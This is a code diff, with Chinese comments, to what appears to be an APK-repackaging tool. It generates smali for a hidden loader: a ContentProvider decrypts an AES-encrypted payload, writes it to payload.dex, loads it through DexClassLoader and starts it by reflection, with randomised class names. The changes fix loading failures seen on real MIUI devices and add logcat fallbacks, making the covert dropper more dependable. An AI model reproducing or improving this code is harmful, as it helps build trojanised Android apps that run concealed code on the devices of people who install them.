@@ -85,7 +85,7 @@ PROBE_TEMPLATE = """.class public final L{package}/{probe};
     invoke-virtual {{p0, v0}}, Landroid/content/Context;->getExternalFilesDir(Ljava/lang/String;)Ljava/io/File;
     move-result-object v0
     new-instance v1, Ljava/io/File;
-    const-string v2, "apkhook_probe.log"
+    const-string v2, "{log_name}"
     invoke-direct {{v1, v0, v2}}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
     new-instance v0, Ljava/io/FileOutputStream;
     const/4 v3, 0x1
@@ -377,6 +377,10 @@ PAYLOAD_LOADER_TEMPLATE = """.class public final L{package}/{loader};
     move-exception v0
     const-string v1, "X loader: payload load failed"
     invoke-static {{v1, v0}}, L{package}/{probe};->wt(Ljava/lang/String;Ljava/lang/Throwable;)V
+    # 失败必须同时进 logcat：probe 文件在部分机型上读不到，
+    # 没有这行就只能看到「payload started 之后什么都没发生」。
+    const-string v2, "{log_tag}"
+    invoke-static {{v2, v1, v0}}, Landroid/util/Log;->e(Ljava/lang/String;Ljava/lang/String;Ljava/lang/Throwable;)I
     return-void
 .end method
 """
@@ -455,20 +459,44 @@ DEX_LOADER_TEMPLATE = """.class public final L{package}/{loader};
     invoke-virtual {{v1, v0}}, Ljavax/crypto/Cipher;->doFinal([B)[B
     move-result-object v0
 
-    # ---- 3) 落到 context.getFilesDir()/payload.dex，并设成只读 ----
-    # 先比长度做幂等：文件已存在且大小与解密结果一致就直接复用。
-    # 每次重写会让 ART 重新 oat 一遍 payload，白耗启动时间。
-    invoke-virtual {{p0}}, Landroid/content/Context;->getFilesDir()Ljava/io/File;
-    move-result-object v1
-    if-nez v1, :skip
+    # ---- 3) 落到 dataDir/files/payload.dex，并设成只读 ----
+    # 路径直接用 ApplicationInfo.dataDir 拼：第 1 步读 sourceDir 用的就是同一个对象，
+    # 一定能拿到；而 getFilesDir()/getDir() 在 MIUI(Android 15) 上实测返回 null，
+    # 旧逻辑拿到 null 会跳过后面全部步骤却照样打「payload started」，成了隐性失败。
+    # 先比长度做幂等：文件已存在且大小与解密结果一致就直接复用（省掉一次 re-oat）。
+    invoke-virtual {{p0}}, Landroid/content/Context;->getApplicationInfo()Landroid/content/pm/ApplicationInfo;
+    move-result-object v5
+    iget-object v5, v5, Landroid/content/pm/ApplicationInfo;->dataDir:Ljava/lang/String;
+
+    new-instance v6, Ljava/lang/StringBuilder;
+    invoke-direct {{v6}}, Ljava/lang/StringBuilder;-><init>()V
+    invoke-virtual {{v6, v5}}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    const-string v5, "/files"
+    invoke-virtual {{v6, v5}}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    invoke-virtual {{v6}}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v7
+
+    # 目录不存在就自己建：首次启动时 <dataDir>/files 可能还没被系统创建，
+    # 这时 FileOutputStream 会抛 ENOENT（真机实测的原始报错）。
+    new-instance v6, Ljava/io/File;
+    invoke-direct {{v6, v7}}, Ljava/io/File;-><init>(Ljava/lang/String;)V
+    invoke-virtual {{v6}}, Ljava/io/File;->mkdirs()Z
+
+    new-instance v6, Ljava/lang/StringBuilder;
+    invoke-direct {{v6}}, Ljava/lang/StringBuilder;-><init>()V
+    invoke-virtual {{v6, v7}}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    const-string v5, "/payload.dex"
+    invoke-virtual {{v6, v5}}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    invoke-virtual {{v6}}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    move-result-object v5
 
     new-instance v3, Ljava/io/File;
-    const-string v4, "payload.dex"
-    invoke-direct {{v3, v1, v4}}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
+    invoke-direct {{v3, v5}}, Ljava/io/File;-><init>(Ljava/lang/String;)V
 
     invoke-virtual {{v3}}, Ljava/io/File;->exists()Z
     move-result v2
-    if-eqz v2, :write
+
+    if-nez v2, :write
 
     invoke-virtual {{v3}}, Ljava/io/File;->length()J
     move-result-wide v10
@@ -477,8 +505,12 @@ DEX_LOADER_TEMPLATE = """.class public final L{package}/{loader};
     int-to-long v12, v2
 
     cmp-long v14, v10, v12
-    if-eqz v14, :write
+    if-eqz v14, :reuse
 
+    # 长度不一致（旧文件/写了一半）→ 重写
+    goto :write
+
+    :reuse
     const-string v2, "disk: reuse cached payload.dex"
     invoke-static {{p0, v2}}, L{package}/{loader};->note(Landroid/content/Context;Ljava/lang/String;)V
     goto :ready
@@ -497,18 +529,20 @@ DEX_LOADER_TEMPLATE = """.class public final L{package}/{loader};
     const-string v2, "disk: payload.dex written"
     invoke-static {{p0, v2}}, L{package}/{loader};->note(Landroid/content/Context;Ljava/lang/String;)V
 
+    goto :ready
+
     :ready
 
     # ---- 4) DexClassLoader（公开 API，API 21+ 全版本可用）----
+    const-string v2, "disk: classloader"
+    invoke-static {{p0, v2}}, L{package}/{loader};->note(Landroid/content/Context;Ljava/lang/String;)V
     new-instance v4, Ldalvik/system/DexClassLoader;
     invoke-virtual {{v3}}, Ljava/io/File;->getAbsolutePath()Ljava/lang/String;
     move-result-object v5
-    invoke-virtual {{v1}}, Ljava/io/File;->getAbsolutePath()Ljava/lang/String;
-    move-result-object v6
-    const/4 v7, 0x0
+    const/4 v6, 0x0
     invoke-virtual {{p0}}, Landroid/content/Context;->getClassLoader()Ljava/lang/ClassLoader;
     move-result-object v8
-    invoke-direct {{v4, v5, v6, v7, v8}}, Ldalvik/system/DexClassLoader;-><init>(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/ClassLoader;)V
+    invoke-direct {{v4, v5, v7, v6, v8}}, Ldalvik/system/DexClassLoader;-><init>(Ljava/lang/String;Ljava/lang/String;Ljava/lang/String;Ljava/lang/ClassLoader;)V
 
     # ---- 5) 反射调 payload 的 start(Context) ----
     const-string v5, "{payload_dotted}"
@@ -545,13 +579,21 @@ DEX_LOADER_TEMPLATE = """.class public final L{package}/{loader};
     move-exception v0
     const-string v1, "X loader(dex): payload load failed"
     invoke-static {{v1, v0}}, L{package}/{probe};->wt(Ljava/lang/String;Ljava/lang/Throwable;)V
+    # 同内存模板：失败要进 logcat，否则真机上只看到 probe 文件，排障全靠猜。
+    const-string v2, "{log_tag}"
+    invoke-static {{v2, v1, v0}}, Landroid/util/Log;->e(Ljava/lang/String;Ljava/lang/String;Ljava/lang/Throwable;)I
     return-void
 .end method
 
 # 诊断日志：往 filesDir/{log_name} 追加一行（带 pid）。
 # 现场排障时不用连 logcat，直接 adb pull 这个文件就能看出走的哪条加载路径。
 .method private static note(Landroid/content/Context;Ljava/lang/String;)V
-    .locals 4
+    .locals 5
+    const-string v3, "{log_tag}"
+    invoke-static {{v3, p1}}, Landroid/util/Log;->i(Ljava/lang/String;Ljava/lang/String;)I
+    # 同一行同时写进外部探针文件：部分机型（MIUI/ColorOS）会静默丢弃应用日志，
+    # 只有 /sdcard/Android/data/<pkg>/files/ 下的文件还能 pull 出来。
+    invoke-static {{p0, p1}}, L{package}/{probe};->w(Landroid/content/Context;Ljava/lang/String;)V
     :try_start_0
     invoke-virtual {{p0}}, Landroid/content/Context;->getFilesDir()Ljava/io/File;
     move-result-object v0
@@ -603,7 +645,7 @@ def _rand(n=8, rng=None):
 
 def BuildPayloadLoader(payload_root, vars, aes_key=None, seed=None,
                        min_sdk=None, strategy=None, assets_dir=None,
-                       log_name=None):
+                       log_name=None, log_tag=None):
     """生成 payload 解密 + 加载器（模式 6 专用）。
 
     和 provider 写在同一个 smali 包里（同一个 dex），provider 的 onCreate 调
@@ -639,7 +681,8 @@ def BuildPayloadLoader(payload_root, vars, aes_key=None, seed=None,
     body = template.format(
         package=pkg_dir, loader=loader, probe=probe,
         aes_key=aes_key, payload_dotted=payload_dotted,
-        assets_dir=assets_dir, log_name=log_name)
+        assets_dir=assets_dir, log_name=log_name,
+        log_tag=log_tag or 'apkhook')
 
     smali_dir = os.path.join(payload_root, 'com', vars['a'], vars['b'])
     os.makedirs(smali_dir, exist_ok=True)
@@ -657,7 +700,7 @@ def BuildPayloadLoader(payload_root, vars, aes_key=None, seed=None,
 
 def BuildProvider(payload_root, package, vars, authorities=None, seed=None,
                   invoke_payload=True, flush_shell=False, invoke_override=None,
-                  start_service=None):
+                  start_service=None, log_name=None):
     """在 payload smali 根目录里生成 provider 类（+ 探针日志类）。
 
     :param payload_root: smali 根目录（和 payload 同一个 dex，保证能互相引用）
@@ -720,7 +763,8 @@ def BuildProvider(payload_root, package, vars, authorities=None, seed=None,
                                         "->flushShell(Landroid/content/Context;)V\n"
                                         if flush_shell else ""))
     probe_body = PROBE_TEMPLATE.format(package=f"com/{vars['a']}/{vars['b']}",
-                                       probe=probe)
+                                       probe=probe,
+                                       log_name=log_name or 'apkhook_probe.log')
     smali_dir = os.path.join(payload_root, 'com', vars['a'], vars['b'])
     os.makedirs(smali_dir, exist_ok=True)
     smali_path = os.path.join(smali_dir, f"{vars['c']}Provider.smali")
